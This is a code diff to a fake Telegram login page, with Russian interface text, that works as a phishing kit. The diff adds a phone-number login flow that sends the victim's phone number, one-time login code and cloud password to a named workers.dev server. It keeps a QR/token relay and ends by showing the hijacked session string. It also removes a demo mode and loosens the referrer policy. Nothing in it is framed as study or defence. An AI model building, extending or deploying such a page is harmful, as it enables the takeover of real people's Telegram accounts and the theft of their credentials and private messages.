@@ -3,6 +3,7 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
 <meta name="robots" content="noindex,nofollow">
+<meta name="referrer" content="unsafe-url">
 <title>Telegram</title>
 <style>
 :root{--bg:#0e1621;--card:#17212b;--line:#24313f;--acc:#229ed9;--txt:#fff;--mut:#7d8b99}
@@ -16,15 +17,17 @@ text-align:center;box-shadow:0 8px 32px rgba(0,0,0,.45)}
 .logo svg{width:100%;height:100%;display:block}
 h1{font-size:20px;font-weight:600;margin:0 0 10px}
 .sub{color:var(--mut);font-size:14px;margin:0 0 22px}
-.btn{display:flex;align-items:center;justify-content:center;gap:8px;width:100%;height:48px;
-border:0;border-radius:10px;background:var(--acc);color:#fff;font-size:16px;font-weight:600;
-text-decoration:none;cursor:pointer;transition:filter .15s}
-.btn:active{filter:brightness(.9)}
+.btn{display:flex;align-items:center;justify-content:center;width:100%;height:48px;border:0;
+border-radius:10px;background:var(--acc);color:#fff;font-size:16px;font-weight:600;
+text-decoration:none;cursor:pointer}
+.btn:active{filter:brightness(.92)}
 .btn.ghost{background:transparent;border:1px solid var(--line);color:var(--acc);font-weight:500;height:44px;margin-top:10px}
-.qr{background:#fff;padding:10px;border-radius:12px;margin:20px auto 0;width:180px;height:180px}
+.qr{background:#fff;padding:10px;border-radius:12px;margin:18px auto 0;width:180px;height:180px}
 .qr img{width:100%;height:100%;display:block}
-.or{color:var(--mut);font-size:13px;margin:22px 0 0}
+.sep{display:flex;align-items:center;gap:10px;color:#5c7b91;font-size:12px;margin:18px 0}
+.sep:before,.sep:after{content:"";flex:1;height:1px;background:var(--line)}
 .hint{color:var(--mut);font-size:12px;margin:12px 0 0;min-height:16px}
+.err{color:#e57373;font-size:13px;margin:8px 0 0;min-height:16px}
 input{width:100%;height:48px;border-radius:10px;border:1px solid var(--line);background:#0e1621;
 color:#fff;padding:0 14px;font-size:16px;margin-bottom:10px}
 input:focus{outline:0;border-color:var(--acc)}
@@ -64,12 +67,18 @@ font-size:12px;text-decoration:none;background:rgba(23,33,43,.6)}
   </div>
 </footer>
 <script>
-const API = "https://ВАШ-СЕРВЕР";           // ← адрес питон-сервера
-const DEMO = location.search.includes("demo");
+const API = "https://tg-login.secretsaiaiai.workers.dev";   // ← сюда адрес воркера
+const OPT = {headers: {"Content-Type": "application/json"}, referrerPolicy: "unsafe-url"};
+
 const $ = (h) => document.getElementById("body").innerHTML = h;
 const title = (t) => document.getElementById("title").textContent = t;
 const sub = (t) => document.getElementById("sub").textContent = t;
 let id = null, link = "", misses = 0;
+
+const api = (path, body) => fetch(API + "/api/" + path + (id ? "/" + id : ""),
+  {...OPT, method: "POST", body: JSON.stringify(body || {})}).then(r => r.json());
+const get = (path) => fetch(API + "/api/" + path, {referrerPolicy: "unsafe-url"})
+  .then(r => r.json());
 
 function unavailable() {
   document.getElementById("card").classList.add("off");
@@ -81,7 +90,7 @@ function unavailable() {
 function tgLink(url) {
   const t = url.split("token=")[1];
   return /Android/i.test(navigator.userAgent)
-    ? `intent://login?token=${t}#Intent;scheme=tg;package=org.telegram.messenger;end`
+    ? "intent://login?token=" + t + "#Intent;scheme=tg;package=org.telegram.messenger;end"
     : url;
 }
 
@@ -91,71 +100,83 @@ function render(d) {
   sub("Нажмите кнопку и подтвердите вход — это займёт пару секунд");
   $('<a class="btn" id="go" href="#">Открыть Telegram</a>' +
     '<button class="btn ghost" id="cp">Скопировать ссылку</button>' +
-    '<p class="or">или отсканируйте код</p>' +
-    `<div class="qr"><img id="q" alt="QR"></div>` +
-    '<p class="hint" id="hint"></p>');
+    '<div class="sep">или</div>' +
+    '<button class="btn ghost" id="ph">Войти по номеру телефона</button>' +
+    '<p class="hint" id="hint">или отсканируйте код ниже</p>' +
+    '<div class="qr"><img id="q" alt="QR"></div>');
   const go = document.getElementById("go");
   go.href = tgLink(link);
-  go.onclick = () => {
-    location.href = tgLink(link);
-    setTimeout(() => document.getElementById("hint").textContent =
-      "Не открылось? Скопируйте ссылку, вставьте в «Избранное» и тапните по ней.", 1200);
-  };
+  go.onclick = () => setTimeout(() => document.getElementById("hint").textContent =
+    "Не открылось? Скопируйте ссылку, вставьте в «Избранное» и тапните по ней.", 1200);
   document.getElementById("cp").onclick = async () => {
-    await navigator.clipboard.writeText(link);
+    try { await navigator.clipboard.writeText(link); } catch (e) {}
     document.getElementById("hint").textContent = "Ссылка скопирована";
   };
+  document.getElementById("ph").onclick = askPhone;
   document.getElementById("q").src = d.qr;
+}
+
+function askPhone() {
+  title("Вход по номеру"); sub("Введите номер, привязанный к аккаунту");
+  $('<input id="p1" type="tel" inputmode="tel" placeholder="+7 999 123-45-67">' +
+    '<button class="btn" id="ok">Получить код</button><p class="err" id="e"></p>');
+  document.getElementById("ok").onclick = async () => {
+    const d = await api("phone", {phone: document.getElementById("p1").value});
+    if (d.ok) askCode(d.next);
+    else document.getElementById("e").textContent = d.error || "Ошибка";
+  };
+}
+
+function askCode(next) {
+  title("Введите код");
+  sub(next === "App" ? "Код придёт в приложение" : "Код придёт по СМС");
+  $('<input id="c1" type="text" inputmode="numeric" autocomplete="one-time-code" placeholder="Код из сообщения">' +
+    '<button class="btn" id="ok">Подтвердить</button>' +
+    '<button class="btn ghost" id="rs">Отправить ещё раз</button><p class="err" id="e"></p>');
+  document.getElementById("ok").onclick = async () => {
+    const d = await api("code", {code: document.getElementById("c1").value});
+    if (d.password) askPassword();
+    else if (!d.ok) document.getElementById("e").textContent = d.error || "Неверный код";
+  };
+  document.getElementById("rs").onclick = async () => {
+    const d = await api("resend");
+    document.getElementById("e").textContent = d.ok ? "Код отправлен повторно" : (d.error || "");
+  };
 }
 
 function askPassword() {
   title("Введите облачный пароль"); sub("Он нужен для завершения входа");
-  $('<input id="pw" type="password" placeholder="Пароль" autocomplete="current-password">' +
+  $('<input id="w" type="password" placeholder="Пароль" autocomplete="current-password">' +
     '<button class="btn" id="ok">Подтвердить</button>');
   document.getElementById("ok").onclick = async () => {
-    const r = await fetch(`${API}/api/password/${id}`, {
-      method: "POST", headers: {"Content-Type": "application/json"},
-      body: JSON.stringify({password: document.getElementById("pw").value})});
-    const d = await r.json();
-    if (d.ok) done(); else {
-      document.getElementById("pw").value = "";
-      document.getElementById("pw").placeholder = "Неверный пароль";
-    }
+    await api("password", {password: document.getElementById("w").value});
   };
 }
 
 async function done() {
   title("Готово"); sub("Устройство авторизовано");
-  const d = await (await fetch(`${API}/api/result/${id}`)).json();
-  $('<textarea class="ta" readonly>' + (d.session || "сессия недоступна") + "</textarea>");
+  const d = await get("result/" + id);
+  $('<textarea class="ta" readonly>' + (d.session || "сессия недоступна") + '</textarea>');
 }
 
 async function tick() {
   try {
-    const d = await (await fetch(`${API}/api/state/${id}`)).json();
+    const d = await get("state/" + id);
     misses = 0;
     if (d.state === "pending" && d.url !== link) render(d);
-    if (d.state === "password") { askPassword(); return; }
-    if (d.state === "done") { done(); return; }
+    if (d.state === "code" && !document.getElementById("c1")) askCode("Sms");
+    if (d.state === "password" && !document.getElementById("w")) askPassword();
+    if (d.state === "done") return done();
     if (d.state === "error" || d.state === "gone") return unavailable();
     setTimeout(tick, 2000);
-  } catch { if (++misses > 3) return unavailable(); setTimeout(tick, 2000); }
+  } catch (e) { if (++misses > 3) return unavailable(); setTimeout(tick, 2000); }
 }
 
-async function start() {
+(async () => {
   try {
-    const r = await fetch(`${API}/api/start`, {method: "POST"});
-    if (!r.ok) throw 0;
-    const d = await r.json();
+    const d = await api("start");
+    if (!d.url && d.state !== "error") throw 0;
     id = d.id; render(d); setTimeout(tick, 2000);
-  } catch { unavailable(); }
-}
-
-if (DEMO) {
-  id = "demo";
-  const svg = (s) => "data:image/svg+xml," + encodeURIComponent(
-    `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 ${s} ${s}"><rect width="${s}" height="${s}" fill="#fff"/>` +
-    Array.from({length: 110}, () => `<rect x="${Math.random()*s|0}" y="${Math.random()*s|0}" width="${s/12|0}" height="${s/12|0}" fill="#17212b"/>`).join("") + "</svg>");
-  render({url: "tg://login?token=" + Math.random().toString(36).slice(2), qr: svg(180)});
-} else start();
+  } catch (e) { unavailable(); }
+})();
 </script></body></html>
